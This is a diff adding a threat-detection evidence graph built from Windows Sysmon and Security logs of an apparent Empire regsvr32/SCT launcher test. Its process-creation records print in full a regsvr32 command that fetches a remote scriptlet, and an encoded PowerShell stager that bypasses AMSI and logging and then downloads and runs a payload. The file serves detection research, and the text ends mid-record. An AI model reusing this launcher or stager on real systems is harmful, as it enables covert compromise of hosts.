+                "source_port": 50256,
+                "destination_ip": "10.10.10.5",
+                "destination_port": 80,
+                "process_name": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+                "process_id": "9076",
+                "process_guid": "{b59756a9-b239-5f17-5307-000000000400}",
+                "raw_record_ref": "jsonl:line:1323",
+                "source_file": "empire_launcher_sct_regsvr32_2020-07-21232741.json"
+              },
+              "original_fields": {
+                "EventID": 3,
+                "SourceName": "Microsoft-Windows-Sysmon",
+                "Hostname": "WORKSTATION5.mordor.local",
+                "@timestamp": "2020-07-22T03:28:09.056Z",
+                "UtcTime": "2020-07-22 03:28:05.401"
+              },
+              "evidence_layer": "observed_telemetry"
+            },
+            {
+              "source_file": "empire_launcher_sct_regsvr32_2020-07-21232741.json",
+              "raw_record_ref": "jsonl:line:1363",
+              "field_projection": "canonical non-null scalars plus unmapped authentication/source clock fields; originals remain upstream",
+              "canonical_fields": {
+                "event_id": "3",
+                "timestamp": "2020-07-22T03:28:13.084000Z",
+                "channel": "Microsoft-Windows-Sysmon/Operational",
+                "provider": "Microsoft-Windows-Sysmon",
+                "host": "WORKSTATION5.mordor.local",
+                "user": "MORDOR\\pgustavo",
+                "source_ip": "172.18.39.5",
+                "source_port": 50258,
+                "destination_ip": "10.10.10.5",
+                "destination_port": 80,
+                "process_name": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+                "process_id": "9076",
+                "process_guid": "{b59756a9-b239-5f17-5307-000000000400}",
+                "raw_record_ref": "jsonl:line:1363",
+                "source_file": "empire_launcher_sct_regsvr32_2020-07-21232741.json"
+              },
+              "original_fields": {
+                "EventID": 3,
+                "SourceName": "Microsoft-Windows-Sysmon",
+                "Hostname": "WORKSTATION5.mordor.local",
+                "@timestamp": "2020-07-22T03:28:13.084Z",
+                "UtcTime": "2020-07-22 03:28:10.513"
+              },
+              "evidence_layer": "observed_telemetry"
+            },
+            {
+              "source_file": "empire_launcher_sct_regsvr32_2020-07-21232741.json",
+              "raw_record_ref": "jsonl:line:1401",
+              "field_projection": "canonical non-null scalars plus unmapped authentication/source clock fields; originals remain upstream",
+              "canonical_fields": {
+                "event_id": "3",
+                "timestamp": "2020-07-22T03:28:19.115000Z",
+                "channel": "Microsoft-Windows-Sysmon/Operational",
+                "provider": "Microsoft-Windows-Sysmon",
+                "host": "WORKSTATION5.mordor.local",
+                "user": "MORDOR\\pgustavo",
+                "source_ip": "172.18.39.5",
+                "source_port": 50259,
+                "destination_ip": "10.10.10.5",
+                "destination_port": 80,
+                "process_name": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+                "process_id": "9076",
+                "process_guid": "{b59756a9-b239-5f17-5307-000000000400}",
+                "raw_record_ref": "jsonl:line:1401",
+                "source_file": "empire_launcher_sct_regsvr32_2020-07-21232741.json"
+              },
+              "original_fields": {
+                "EventID": 3,
+                "SourceName": "Microsoft-Windows-Sysmon",
+                "Hostname": "WORKSTATION5.mordor.local",
+                "@timestamp": "2020-07-22T03:28:19.115Z",
+                "UtcTime": "2020-07-22 03:28:15.624"
+              },
+              "evidence_layer": "observed_telemetry"
+            },
+            {
+              "source_file": "empire_launcher_sct_regsvr32_2020-07-21232741.json",
+              "raw_record_ref": "jsonl:line:1437",
+              "field_projection": "canonical non-null scalars plus unmapped authentication/source clock fields; originals remain upstream",
+              "canonical_fields": {
+                "event_id": "3",
+                "timestamp": "2020-07-22T03:28:24.161000Z",
+                "channel": "Microsoft-Windows-Sysmon/Operational",
+                "provider": "Microsoft-Windows-Sysmon",
+                "host": "WORKSTATION5.mordor.local",
+                "user": "MORDOR\\pgustavo",
+                "source_ip": "172.18.39.5",
+                "source_port": 50260,
+                "destination_ip": "10.10.10.5",
+                "destination_port": 80,
+                "process_name": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+                "process_id": "9076",
+                "process_guid": "{b59756a9-b239-5f17-5307-000000000400}",
+                "raw_record_ref": "jsonl:line:1437",
+                "source_file": "empire_launcher_sct_regsvr32_2020-07-21232741.json"
+              },
+              "original_fields": {
+                "EventID": 3,
+                "SourceName": "Microsoft-Windows-Sysmon",
+                "Hostname": "WORKSTATION5.mordor.local",
+                "@timestamp": "2020-07-22T03:28:24.161Z",
+                "UtcTime": "2020-07-22 03:28:20.745"
+              },
+              "evidence_layer": "observed_telemetry"
+            },
+            {
+              "source_file": "empire_launcher_sct_regsvr32_2020-07-21232741.json",
+              "raw_record_ref": "jsonl:line:2154",
+              "field_projection": "canonical non-null scalars plus unmapped authentication/source clock fields; originals remain upstream",
+              "canonical_fields": {
+                "event_id": "3",
+                "timestamp": "2020-07-22T03:28:28.429000Z",
+                "channel": "Microsoft-Windows-Sysmon/Operational",
+                "provider": "Microsoft-Windows-Sysmon",
+                "host": "WORKSTATION5.mordor.local",
+                "user": "MORDOR\\pgustavo",
+                "source_ip": "172.18.39.5",
+                "source_port": 50261,
+                "destination_ip": "10.10.10.5",
+                "destination_port": 80,
+                "process_name": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+                "process_id": "9076",
+                "process_guid": "{b59756a9-b239-5f17-5307-000000000400}",
+                "raw_record_ref": "jsonl:line:2154",
+                "source_file": "empire_launcher_sct_regsvr32_2020-07-21232741.json"
+              },
+              "original_fields": {
+                "EventID": 3,
+                "SourceName": "Microsoft-Windows-Sysmon",
+                "Hostname": "WORKSTATION5.mordor.local",
+                "@timestamp": "2020-07-22T03:28:28.429Z",
+                "UtcTime": "2020-07-22 03:28:25.845"
+              },
+              "evidence_layer": "observed_telemetry"
+            }
+          ],
+          "connection_summary": {
+            "process_key": "process-1a7b3c442952cc5a",
+            "process_name": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+            "observation_count": 9,
+            "destinations": [
+              {
+                "ip": "10.10.10.5",
+                "port": 80,
+                "observations": 9
+              }
+            ],
+            "start": "2020-07-22T03:27:57.014000Z",
+            "end": "2020-07-22T03:28:28.429000Z",
+            "correlation_basis": "host_guid_lifetime",
+            "assessment": "suspicious_network_context_not_confirmed_C2"
+          }
+        }
+      },
+      "evidence_ids": [
+        "connections-process-1a7b3c442952cc5a"
+      ],
+      "source_references": [
+        {
+          "source_file": "empire_launcher_sct_regsvr32_2020-07-21232741.json",
+          "raw_record_ref": "jsonl:line:1189"
+        },
+        {
+          "source_file": "empire_launcher_sct_regsvr32_2020-07-21232741.json",
+          "raw_record_ref": "jsonl:line:1192"
+        },
+        {
+          "source_file": "empire_launcher_sct_regsvr32_2020-07-21232741.json",
+          "raw_record_ref": "jsonl:line:1213"
+        },
+        {
+          "source_file": "empire_launcher_sct_regsvr32_2020-07-21232741.json",
+          "raw_record_ref": "jsonl:line:1284"
+        },
+        {
+          "source_file": "empire_launcher_sct_regsvr32_2020-07-21232741.json",
+          "raw_record_ref": "jsonl:line:1323"
+        },
+        {
+          "source_file": "empire_launcher_sct_regsvr32_2020-07-21232741.json",
+          "raw_record_ref": "jsonl:line:1363"
+        },
+        {
+          "source_file": "empire_launcher_sct_regsvr32_2020-07-21232741.json",
+          "raw_record_ref": "jsonl:line:1401"
+        },
+        {
+          "source_file": "empire_launcher_sct_regsvr32_2020-07-21232741.json",
+          "raw_record_ref": "jsonl:line:1437"
+        },
+        {
+          "source_file": "empire_launcher_sct_regsvr32_2020-07-21232741.json",
+          "raw_record_ref": "jsonl:line:2154"
+        }
+      ],
+      "dimensions": [
+        "evidence",
+        "fact",
+        "provenance"
+      ]
+    },
+    {
+      "node_id": "graph-node--9250fc628c934915aebf997dea609105924dcc6e62dbc514d0467767642d6d39",
+      "node_type": "sigma_finding",
+      "label": "Potentially Suspicious Child Process Of Regsvr32",
+      "status": "candidate",
+      "source": {
+        "object_type": "sigma_finding",
+        "object_id": "sigma-6f0947a4-1c5e-4e0d-8ac7-53159b8f23ca",
+        "json_pointer": "/sigma_findings/1"
+      },
+      "attributes": {
+        "rule_id": "6f0947a4-1c5e-4e0d-8ac7-53159b8f23ca",
+        "rule_title": "Potentially Suspicious Child Process Of Regsvr32",
+        "rule_sha256": "53bc06be29973d961a958f66b6640a8c8bfe04c4eb8e2bf385b14ee8a3b14380",
+        "observation_match_ids": [
+          "jsonl:line:224",
+          "jsonl:line:283"
+        ],
+        "behavior_match_ids": [
+          "creation-process-1a7b3c442952cc5a"
+        ],
+        "caveats": [
+          "Raw-field tri-state subset; matches are detection hypotheses, not attack success. Unknown selections/exclusions remain indeterminate."
+        ]
+      },
+      "evidence_ids": [
+        "creation-process-1a7b3c442952cc5a"
+      ],
+      "source_references": [
+        {
+          "source_file": "empire_launcher_sct_regsvr32_2020-07-21232741.json",
+          "raw_record_ref": "jsonl:line:224"
+        },
+        {
+          "source_file": "empire_launcher_sct_regsvr32_2020-07-21232741.json",
+          "raw_record_ref": "jsonl:line:283"
+        }
+      ],
+      "dimensions": [
+        "evidence",
+        "provenance",
+        "sigma_rule"
+      ]
+    },
+    {
+      "node_id": "graph-node--a82b8b770608fac624d99c818e604417ba78353e31a0ecf35a85f45008f30b8c",
+      "node_type": "entity",
+      "label": "10.10.10.5:80",
+      "status": "observed",
+      "source": {
+        "object_type": "entity",
+        "object_id": "endpoint-86770fc516c81dd9",
+        "json_pointer": "/entities/5"
+      },
+      "attributes": {
+        "entity_type": "network_endpoint",
+        "name": "10.10.10.5:80",
+        "attributes": {
+          "ip": "10.10.10.5",
+          "port": 80,
+          "role": "observed_destination"
+        }
+      },
+      "evidence_ids": [
+        "connections-process-1a7b3c442952cc5a"
+      ],
+      "source_references": [],
+      "dimensions": [
+        "entity",
+        "provenance"
+      ]
+    },
+    {
+      "node_id": "graph-node--b20021ced44d91ea8cd68bd46983439728bae3cf9132cd11ef7010dc46db18d4",
+      "node_type": "limitation",
+      "label": "Network and process identity links are inferred from host/GUID/lifetime; PID fallback stops at next creation/exit and has a bounded age. Ambiguous links remain separate.",
+      "status": "reviewable",
+      "source": {
+        "object_type": "limitation",
+        "object_id": null,
+        "json_pointer": "/summary/limitations/1"
+      },
+      "attributes": {},
+      "evidence_ids": [],
+      "source_references": [],
+      "dimensions": [
+        "provenance"
+      ]
+    },
+    {
+      "node_id": "graph-node--bb148781575d1fd2e4a493fe7cc03689e381ef5ad705bd4289ab8ef7a5d6dabc",
+      "node_type": "evidence",
+      "label": "regsvr32.exe created powershell.exe; Security/Sysmon observations describe one creation.",
+      "status": "observed",
+      "source": {
+        "object_type": "evidence",
+        "object_id": "creation-process-1a7b3c442952cc5a",
+        "json_pointer": "/evidence/1"
+      },
+      "attributes": {
+        "evidence_type": "process_creation",
+        "summary": "regsvr32.exe created powershell.exe; Security/Sysmon observations describe one creation.",
+        "observations": [
+          {
+            "source_file": "empire_launcher_sct_regsvr32_2020-07-21232741.json",
+            "raw_record_ref": "jsonl:line:224",
+            "provider": "Microsoft-Windows-Sysmon",
+            "event_id": "1",
+            "timestamp": "2020-07-22T03:27:54.604000Z"
+          },
+          {
+            "source_file": "empire_launcher_sct_regsvr32_2020-07-21232741.json",
+            "raw_record_ref": "jsonl:line:283",
+            "provider": "Microsoft-Windows-Security-Auditing",
+            "event_id": "4688",
+            "timestamp": "2020-07-22T03:27:54.620000Z"
+          }
+        ],
+        "source_observations": [
+          {
+            "source_file": "empire_launcher_sct_regsvr32_2020-07-21232741.json",
+            "raw_record_ref": "jsonl:line:224",
+            "field_projection": "canonical non-null scalars plus unmapped authentication/source clock fields; originals remain upstream",
+            "canonical_fields": {
+              "event_id": "1",
+              "timestamp": "2020-07-22T03:27:54.604000Z",
+              "channel": "Microsoft-Windows-Sysmon/Operational",
+              "provider": "Microsoft-Windows-Sysmon",
+              "host": "WORKSTATION5.mordor.local",
+              "user": "MORDOR\\pgustavo",
+              "process_name": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+              "process_id": "9076",
+              "process_guid": "{b59756a9-b239-5f17-5307-000000000400}",
+              "parent_process_name": "C:\\Windows\\System32\\regsvr32.exe",
+              "parent_process_id": "9384",
+              "parent_process_guid": "{b59756a9-b238-5f17-5207-000000000400}",
+              "command_line": "\"C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe\" -noP -sta -w 1 -enc  SQBGACgAJABQAFMAVgBFAHIAcwBJAG8ATgBUAGEAQgBMAGUALgBQAFMAVgBFAFIAUwBJAE8AbgAuAE0AQQBKAG8AUgAgAC0ARwBlACAAMwApAHsAJAA1ADcAYQBmADAAPQBbAHIAZQBGAF0ALgBBAHMAUwBFAE0AQgBsAFkALgBHAEUAdABUAHkAUABlACgAJwBTAHkAcwB0AGUAbQAuAE0AYQBuAGEAZwBlAG0AZQBuAHQALgBBAHUAdABvAG0AYQB0AGkAbwBuAC4AVQB0AGkAbABzACcAKQAuACIARwBFAFQARgBJAGUAYABMAGQAIgAoACcAYwBhAGMAaABlAGQARwByAG8AdQBwAFAAbwBsAGkAYwB5AFMAZQB0AHQAaQBuAGcAcwAnACwAJwBOACcAKwAnAG8AbgBQAHUAYgBsAGkAYwAsAFMAdABhAHQAaQBjACcAKQA7AEkAZgAoACQANQA3AGEAZgAwACkAewAkADQAOABhAGMANgA9ACQANQA3AEEAZgAwAC4ARwBFAHQAVgBhAEwAdQBlACgAJABuAHUATABsACkAOwBJAGYAKAAkADQAOABBAGMANgBbACcAUwBjAHIAaQBwAHQAQgAnACsAJwBsAG8AYwBrAEwAbwBnAGcAaQBuAGcAJwBdACkAewAkADQAOABBAGMANgBbACcAUwBjAHIAaQBwAHQAQgAnACsAJwBsAG8AYwBrAEwAbwBnAGcAaQBuAGcAJwBdAFsAJwBFAG4AYQBiAGwAZQBTAGMAcgBpAHAAdABCACcAKwAnAGwAbwBjAGsATABvAGcAZwBpAG4AZwAnAF0APQAwADsAJAA0ADgAQQBjADYAWwAnAFMAYwByAGkAcAB0AEIAJwArACcAbABvAGMAawBMAG8AZwBnAGkAbgBnACcAXQBbACcARQBuAGEAYgBsAGUAUwBjAHIAaQBwAHQAQgBsAG8AYwBrAEkAbgB2AG8AYwBhAHQAaQBvAG4ATABvAGcAZwBpAG4AZwAnAF0APQAwAH0AJAB2AGEATAA9AFsAQwBvAGwATABFAEMAVABpAE8ATgBzAC4ARwBlAE4ARQByAGkAYwAuAEQAaQBjAFQAaQBPAG4AYQByAFkAWwBzAHQAUgBpAE4ARwAsAFMAWQBTAFQAZQBNAC4ATwBCAGoAZQBjAHQAXQBdADoAOgBuAEUAVwAoACkAOwAkAFYAQQBMAC4AQQBEAEQAKAAnAEUAbgBhAGIAbABlAFMAYwByAGkAcAB0AEIAJwArACcAbABvAGMAawBMAG8AZwBnAGkAbgBnACcALAAwACkAOwAkAHYAYQBMAC4AQQBkAGQAKAAnAEUAbgBhAGIAbABlAFMAYwByAGkAcAB0AEIAbABvAGMAawBJAG4AdgBvAGMAYQB0AGkAbwBuAEwAbwBnAGcAaQBuAGcAJwAsADAAKQA7ACQANAA4AEEAYwA2AFsAJwBIAEsARQBZAF8ATABPAEMAQQBMAF8ATQBBAEMASABJAE4ARQBcAFMAbwBmAHQAdwBhAHIAZQBcAFAAbwBsAGkAYwBpAGUAcwBcAE0AaQBjAHIAbwBzAG8AZgB0AFwAVwBpAG4AZABvAHcAcwBcAFAAbwB3AGUAcgBTAGgAZQBsAGwAXABTAGMAcgBpAHAAdABCACcAKwAnAGwAbwBjAGsATABvAGcAZwBpAG4AZwAnAF0APQAkAFYAQQBsAH0ARQBMAHMAZQB7AFsAUwBDAFIASQBwAHQAQgBsAE8AYwBLAF0ALgAiAEcAZQB0AEYAaQBlAGAATABkACIAKAAnAHMAaQBnAG4AYQB0AHUAcgBlAHMAJwAsACcATgAnACsAJwBvAG4AUAB1AGIAbABpAGMALABTAHQAYQB0AGkAYwAnACkALgBTAGUAdABWAEEATABVAEUAKAAkAE4AdQBsAEwALAAoAE4ARQBXAC0ATwBCAEoARQBDAFQAIABDAG8ATABsAGUAYwB0AEkATwBuAFMALgBHAEUATgBFAFIAaQBDAC4ASABBAHMAaABTAEUAdABbAFMAdAByAEkATgBHAF0AKQApAH0AJABSAEUAZgA9AFsAUgBFAGYAXQAuAEEAUwBzAGUAbQBCAGwAeQAuAEcAZQB0AFQAWQBQAEUAKAAnAFMAeQBzAHQAZQBtAC4ATQBhAG4AYQBnAGUAbQBlAG4AdAAuAEEAdQB0AG8AbQBhAHQAaQBvAG4ALgBBAG0AcwBpACcAKwAnAFUAdABpAGwAcwAnACkAOwAkAFIAZQBGAC4ARwBlAHQARgBJAGUATABEACgAJwBhAG0AcwBpAEkAbgBpAHQARgAnACsAJwBhAGkAbABlAGQAJwAsACcATgBvAG4AUAB1AGIAbABpAGMALABTAHQAYQB0AGkAYwAnACkALgBTAGUAVABWAEEAbAB1AGUAKAAkAG4AdQBMAGwALAAkAHQAcgBVAGUAKQA7AH0AOwBbAFMAWQBTAFQARQBNAC4ATgBlAFQALgBTAEUAUgB2AGkAYwBFAFAAbwBJAG4AVABNAEEAbgBBAGcARQBSAF0AOgA6AEUAWABQAEUAQwBUADEAMAAwAEMAbwBOAFQASQBuAHUARQA9ADAAOwAkAGEAOQA0ADgANgA9AE4AZQB3AC0ATwBiAEoARQBDAFQAIABTAHkAcwBUAEUAbQAuAE4ARQB0AC4AVwBlAGIAQwBsAEkARQBOAHQAOwAkAHUAPQAnAE0AbwB6AGkAbABsAGEALwA1AC4AMAAgACgAVwBpAG4AZABvAHcAcwAgAE4AVAAgADYALgAxADsAIABXAE8AVwA2ADQAOwAgAFQAcgBpAGQAZQBuAHQALwA3AC4AMAA7ACAAcgB2ADoAMQAxAC4AMAApACAAbABpAGsAZQAgAEcAZQBjAGsAbwAnADsAJABzAGUAcgA9ACQAKABbAFQARQB4AFQALgBFAG4AQwBPAGQAaQBuAGcAXQA6ADoAVQBOAEkAQwBvAGQARQAuAEcARQBUAFMAdAByAGkATgBHACgAWwBDAG8ATgBWAGUAUgB0AF0AOgA6AEYAUgBvAE0AQgBBAFMAZQA2ADQAUwB0AFIAaQBOAEcAKAAnAGEAQQBCADAAQQBIAFEAQQBjAEEAQQA2AEEAQwA4AEEATAB3AEEAeABBAEQAQQBBAEwAZwBBAHgAQQBEAEEAQQBMAGcAQQB4AEEARABBAEEATABnAEEAMQBBAEQAbwBBAE8AQQBBAHcAQQBBAD0APQAnACkAKQApADsAJAB0AD0AJwAvAGwAbwBnAGkAbgAvAHAAcgBvAGMAZQBzAHMALgBwAGgAcAAnADsAJABBADkANAA4ADYALgBIAGUAYQBkAEUAcgBzAC4AQQBEAGQAKAAnAFUAcwBlAHIALQBBAGcAZQBuAHQAJwAsACQAdQApADsAJABhADkANAA4ADYALgBQAFIATwBYAFkAPQBbAFMAeQBTAHQARQBtAC4ATgBlAFQALgBXAGUAYgBSAGUAUQB1AGUAcwB0AF0AOgA6AEQAZQBGAGEAVQBsAFQAVwBFAEIAUAByAE8AWABZADsAJABhADkANAA4ADYALgBQAFIATwBYAFkALgBDAFIAZQBkAEUATgB0AGkAYQBsAHMAIAA9ACAAWwBTAHkAUwBUAEUAbQAuAE4ARQB0AC4AQwByAGUARABFAE4AdABpAEEAbABDAGEAQwBIAGUAXQA6ADoARABFAGYAYQBVAEwAdABOAGUAdAB3AG8AUgBrAEMAUgBFAEQAZQBOAHQASQBBAGwAcwA7ACQAUwBjAHIAaQBwAHQAOgBQAHIAbwB4AHkAIAA9ACAAJABhADkANAA4ADYALgBQAHIAbwB4AHkAOwAkAEsAPQBbAFMAeQBzAFQARQBtAC4AVABlAFgAVAAuAEUAbgBDAG8ARABpAE4ARwBdADoAOgBBAFMAQwBJAEkALgBHAEUAVABCAFkAdABFAHMAKAAnADkAbABLAE0ATAAlAFQAQwAuAGoAbwA1AEgAQAA6AD8APgAwAG4AdQB2AFcAUwBlACoAYgBGAEkAfQBdAEUAQQAnACkAOwAkAFIAPQB7ACQARAAsACQASwA9ACQAQQByAEcAUwA7ACQAUwA9ADAALgAuADIANQA1ADsAMAAuAC4AMgA1ADUAfAAlAHsAJABKAD0AKAAkAEoAKwAkAFMAWwAkAF8AXQArACQASwBbACQAXwAlACQASwAuAEMAbwBVAE4AVABdACkAJQAyADUANgA7ACQAUwBbACQAXwBdACwAJABTAFsAJABKAF0APQAkAFMAWwAkAEoAXQAsACQAUwBbACQAXwBdAH0AOwAkAEQAfAAlAHsAJABJAD0AKAAkAEkAKwAxACkAJQAyADUANgA7ACQASAA9ACgAJABIACsAJABTAFsAJABJAF0AKQAlADIANQA2ADsAJABTAFsAJABJAF0ALAAkAFMAWwAkAEgAXQA9ACQAUwBbACQASABdACwAJABTAFsAJABJAF0AOwAkAF8ALQBiAFgAbwBSACQAUwBbACgAJABTAFsAJABJAF0AKwAkAFMAWwAkAEgAXQApACUAMgA1ADYAXQB9AH0AOwAkAEEAOQA0ADgANgAuAEgARQBBAEQAZQBSAHMALgBBAGQAZAAoACIAQwBvAG8AawBpAGUAIgAsACIASABDAHAATwBBAGMAbQBHAGQASQBPAEsAZwA9AGsAaABlAFQAegBZAGsAYgAyAFoATABJAEoAaQB0AGMANwBaAFgAbAA0AHgAeABzAHkAaABjAD0AIgApADsAJABkAGEAdABBAD0AJABhADkANAA4ADYALgBEAE8AdwBOAGwAbwBhAGQARABhAHQAQQAoACQAcwBlAFIAKwAkAFQAKQA7ACQASQB2AD0AJABEAEEAVABhAFsAMAAuAC4AMwBdADsAJABEAGEAVABhAD0AJABEAEEAVABhAFsANAAuAC4AJABkAGEAdABBAC4AbABFAG4ARwB0AGgAXQA7AC0AagBPAGkAbgBbAEMASABhAFIAWwBdAF0AKAAmACAAJABSACAAJABEAEEAdABhACAAKAAkAEkAVgArACQASwApACkAfABJAEUAWAA=",
+              "parent_command_line": "\"C:\\windows\\system32\\regsvr32.exe\" /s /n /u /i:http://10.10.10.5:8444/launcher.sct scrobj.dll",
+              "raw_record_ref": "jsonl:line:224",
+              "source_file": "empire_launcher_sct_regsvr32_2020-07-21232741.json"
+            },
+            "original_fields": {
+              "EventID": 1,
+              "SourceName": "Microsoft-Windows-Sysmon",
+              "Hostname": "WORKSTATION5.mordor.local",
+              "@timestamp": "2020-07-22T03:27:54.604Z",
+              "UtcTime": "2020-07-22 03:27:53.065",
+              "OriginalFileName": "PowerShell.EXE"
+            },
+            "evidence_layer": "observed_telemetry"
+          },
+          {
+            "source_file": "empire_launcher_sct_regsvr32_2020-07-21232741.json",
+            "raw_record_ref": "jsonl:line:283",
+            "field_projection": "canonical non-null scalars plus unmapped authentication/source clock fields; originals remain upstream",
+            "canonical_fields": {
+              "event_id": "4688",
+              "timestamp": "2020-07-22T03:27:54.620000Z",
+              "channel": "Security",
+              "provider": "Microsoft-Windows-Security-Auditing",
+              "host": "WORKSTATION5.mordor.local",
+              "subject_user": "pgustavo",
+              "process_name": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+              "process_id": "0x2374",
+              "parent_process_name": "C:\\Windows\\System32\\regsvr32.exe",
+              "parent_process_id": "0x24a8",
+              "command_line": "\"C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe\" -noP -sta -w 1 -enc  SQBGACgAJABQAFMAVgBFAHIAcwBJAG8ATgBUAGEAQgBMAGUALgBQAFMAVgBFAFIAUwBJAE8AbgAuAE0AQQBKAG8AUgAgAC0ARwBlACAAMwApAHsAJAA1ADcAYQBmADAAPQBbAHIAZQBGAF0ALgBBAHMAUwBFAE0AQgBsAFkALgBHAEUAdABUAHkAUABlACgAJwBTAHkAcwB0AGUAbQAuAE0AYQBuAGEAZwBlAG0AZQBuAHQALgBBAHUAdABvAG0AYQB0AGkAbwBuAC4AVQB0AGkAbABzACcAKQAuACIARwBFAFQARgBJAGUAYABMAGQAIgAoACcAYwBhAGMAaABlAGQARwByAG8AdQBwAFAAbwBsAGkAYwB5AFMAZQB0AHQAaQBuAGcAcwAnACwAJwBOACcAKwAnAG8AbgBQAHUAYgBsAGkAYwAsAFMAdABhAHQAaQBjACcAKQA7AEkAZgAoACQANQA3AGEAZgAwACkAewAkADQAOABhAGMANgA9ACQANQA3AEEAZgAwAC4ARwBFAHQAVgBhAEwAdQBlACgAJABuAHUATABsACkAOwBJAGYAKAAkADQAOABBAGMANgBbACcAUwBjAHIAaQBwAHQAQgAnACsAJwBsAG8AYwBrAEwAbwBnAGcAaQBuAGcAJwBdACkAewAkADQAOABBAGMANgBbACcAUwBjAHIAaQBwAHQAQgAnACsAJwBsAG8AYwBrAEwAbwBnAGcAaQBuAGcAJwBdAFsAJwBFAG4AYQBiAGwAZQBTAGMAcgBpAHAAdABCACcAKwAnAGwAbwBjAGsATABvAGcAZwBpAG4AZwAnAF0APQAwADsAJAA0ADgAQQBjADYAWwAnAFMAYwByAGkAcAB0AEIAJwArACcAbABvAGMAawBMAG8AZwBnAGkAbgBnACcAXQBbACcARQBuAGEAYgBsAGUAUwBjAHIAaQBwAHQAQgBsAG8AYwBrAEkAbgB2AG8AYwBhAHQAaQBvAG4ATABvAGcAZwBpAG4AZwAnAF0APQAwAH0AJAB2AGEATAA9AFsAQwBvAGwATABFAEMAVABpAE8ATgBzAC4ARwBlAE4ARQByAGkAYwAuAEQAaQBjAFQAaQBPAG4AYQByAFkAWwBzAHQAUgBpAE4ARwAsAFMAWQBTAFQAZQBNAC4ATwBCAGoAZQBjAHQAXQBdADoAOgBuAEUAVwAoACkAOwAkAFYAQQBMAC4AQQBEAEQAKAAnAEUAbgBhAGIAbABlAFMAYwByAGkAcAB0AEIAJwArACcAbABvAGMAawBMAG8AZwBnAGkAbgBnACcALAAwACkAOwAkAHYAYQBMAC4AQQBkAGQAKAAnAEUAbgBhAGIAbABlAFMAYwByAGkAcAB0AEIAbABvAGMAawBJAG4AdgBvAGMAYQB0AGkAbwBuAEwAbwBnAGcAaQBuAGcAJwAsADAAKQA7ACQANAA4AEEAYwA2AFsAJwBIAEsARQBZAF8ATABPAEMAQQBMAF8ATQBBAEMASABJAE4ARQBcAFMAbwBmAHQAdwBhAHIAZQBcAFAAbwBsAGkAYwBpAGUAcwBcAE0AaQBjAHIAbwBzAG8AZgB0AFwAVwBpAG4AZABvAHcAcwBcAFAAbwB3AGUAcgBTAGgAZQBsAGwAXABTAGMAcgBpAHAAdABCACcAKwAnAGwAbwBjAGsATABvAGcAZwBpAG4AZwAnAF0APQAkAFYAQQBsAH0ARQBMAHMAZQB7AFsAUwBDAFIASQBwAHQAQgBsAE8AYwBLAF0ALgAiAEcAZQB0AEYAaQBlAGAATABkACIAKAAnAHMAaQBnAG4AYQB0AHUAcgBlAHMAJwAsACcATgAnACsAJwBvAG4AUAB1AGIAbABpAGMALABTAHQAYQB0AGkAYwAnACkALgBTAGUAdABWAEEATABVAEUAKAAkAE4AdQBsAEwALAAoAE4ARQBXAC0ATwBCAEoARQBDAFQAIABDAG8ATABsAGUAYwB0AEkATwBuAFMALgBHAEUATgBFAFIAaQBDAC4ASABBAHMAaABTAEUAdABbAFMAdAByAEkATgBHAF0AKQApAH0AJABSAEUAZgA9AFsAUgBFAGYAXQAuAEEAUwBzAGUAbQBCAGwAeQAuAEcAZQB0AFQAWQBQAEUAKAAnAFMAeQBzAHQAZQBtAC4ATQBhAG4AYQBnAGUAbQBlAG4AdAAuAEEAdQB0AG8AbQBhAHQAaQBvAG4ALgBBAG0AcwBpACcAKwAnAFUAdABpAGwAcwAnACkAOwAkAFIAZQBGAC4ARwBlAHQARgBJAGUATABEACgAJwBhAG0AcwBpAEkAbgBpAHQARgAnACsAJwBhAGkAbABlAGQAJwAsACcATgBvAG4AUAB1AGIAbABpAGMALABTAHQAYQB0AGkAYwAnACkALgBTAGUAVABWAEEAbAB1AGUAKAAkAG4AdQBMAGwALAAkAHQAcgBVAGUAKQA7AH0AOwBbAFMAWQBTAFQARQBNAC4ATgBlAFQALgBTAEUAUgB2AGkAYwBFAFAAbwBJAG4AVABNAEEAbgBBAGcARQBSAF0AOgA6AEUAWABQAEUAQwBUADEAMAAwAEMAbwBOAFQASQBuAHUARQA9ADAAOwAkAGEAOQA0ADgANgA9AE4AZQB3AC0ATwBiAEoARQBDAFQAIABTAHkAcwBUAEUAbQAuAE4ARQB0AC4AVwBlAGIAQwBsAEkARQBOAHQAOwAkAHUAPQAnAE0AbwB6AGkAbABsAGEALwA1AC4AMAAgACgAVwBpAG4AZABvAHcAcwAgAE4AVAAgADYALgAxADsAIABXAE8AVwA2ADQAOwAgAFQAcgBpAGQAZQBuAHQALwA3AC4AMAA7ACAAcgB2ADoAMQAxAC4AMAApACAAbABpAGsAZQAgAEcAZQBjAGsAbwAnADsAJABzAGUAcgA9ACQAKABbAFQARQB4AFQALgBFAG4AQwBPAGQAaQBuAGcAXQA6ADoAVQBOAEkAQwBvAGQARQAuAEcARQBUAFMAdAByAGkATgBHACgAWwBDAG8ATgBWAGUAUgB0AF0AOgA6AEYAUgBvAE0AQgBBAFMAZQA2ADQAUwB0AFIAaQBOAEcAKAAnAGEAQQBCADAAQQBIAFEAQQBjAEEAQQA2AEEAQwA4AEEATAB3AEEAeABBAEQAQQBBAEwAZwBBAHgAQQBEAEEAQQBMAGcAQQB4AEEARABBAEEATABnAEEAMQBBAEQAbwBBAE8AQQBBAHcAQQBBAD0APQAnACkAKQApADsAJAB0AD0AJwAvAGwAbwBnAGkAbgAvAHAAcgBvAGMAZQBzAHMALgBwAGgAcAAnADsAJABBADkANAA4ADYALgBIAGUAYQBkAEUAcgBzAC4AQQBEAGQAKAAnAFUAcwBlAHIALQBBAGcAZQBuAHQAJwAsACQAdQApADsAJABhADkANAA4ADYALgBQAFIATwBYAFkAPQBbAFMAeQBTAHQARQBtAC4ATgBlAFQALgBXAGUAYgBSAGUAUQB1AGUAcwB0AF0AOgA6AEQAZ